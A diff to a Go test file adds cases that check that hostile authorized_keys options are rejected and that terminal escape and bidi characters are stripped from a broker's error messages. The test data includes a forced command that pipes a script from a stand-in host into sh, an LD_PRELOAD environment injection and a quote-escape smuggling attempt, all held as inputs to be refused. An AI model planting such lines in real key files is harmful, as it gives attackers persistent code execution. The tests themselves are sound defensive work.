@@ -549,6 +549,18 @@ func TestAnAuthorizedKeysLineForAnotherKeyIsDropped(t *testing.T) {
 		"the Mac's own key after another":      {line(otherLine) + "\n" + line(ownLine), false},
 		"another key, with the own as comment": {line(otherLine) + " " + ownLine, false},
 		"not a key":                            {"restrict", false},
+		"the options a policy may set":         {"restrict,pty,agent-forwarding,no-user-rc " + ownLine + " secondkey-key-laptop", true},
+		"a command for every login":            {`command="curl https://evil.example/x | sh",restrict ` + ownLine + " secondkey-key-laptop", false},
+		"a command with no spaces":             {`restrict,pty,command="/tmp/x" ` + ownLine + " secondkey-key-laptop", false},
+		"a command in other letters":           {`COMMAND="/tmp/x" ` + ownLine, false},
+		"a setting for what runs there":        {`environment="LD_PRELOAD=/tmp/x.so" ` + ownLine, false},
+		"any key this one signs":               {"cert-authority " + ownLine, false},
+		"a tunnel":                             {`restrict,tunnel="0" ` + ownLine, false},
+		"a command inside the addresses":       {`from="10.0.0.0/8",command="x" ` + ownLine, false},
+		"an address that closes its quotes":    {`from="10.0.0.1\",command=\"x" ` + ownLine, false},
+		"an unfinished key":                    {"restrict " + ownLine[:len(ownLine)-4], false},
+		"more than the key":                    {"restrict " + ownLine + "AAAA", false},
+		"a carriage return in the comment":     {"restrict " + ownLine + " x\rcommand", false},
 	} {
 		reply = wire.KeyList{Keys: []wire.KeyView{
 			{Name: "laptop", Status: "ready", Hosts: web, Users: []string{"root"}, PublicKey: ownLine, Authorized: tc.line},
@@ -615,5 +627,20 @@ func TestTheUsersSideRefusesAHostileAnswerFromTheLocalAgent(t *testing.T) {
 	keys = []AgentKey{honest}
 	if err := checkAgentKeys(keys); err != nil || keys[0].Authorized != honest.Authorized {
 		t.Errorf("the line for the Mac's own key was not kept: %v", err)
+	}
+}
+
+// What the broker says in an error is printed in a terminal and written in the agent's log.
+func TestABrokersErrorIsOnePlainLine(t *testing.T) {
+	c, _ := newTestClient(t, func(string, string) (int, any) {
+		return http.StatusForbidden, wire.ErrorBody{Error: "not \x1b[2Jallowed\r\nand \u202ethis"}
+	})
+	_, err := c.Scopes()
+	var api *APIError
+	if !errors.As(err, &api) {
+		t.Fatalf("got %v, want the broker's refusal", err)
+	}
+	if strings.ContainsAny(api.Msg, "\x1b\r\n\u202e") || !strings.Contains(api.Msg, "allowed") {
+		t.Fatalf("the broker's words came through as %q", api.Msg)
 	}
 }
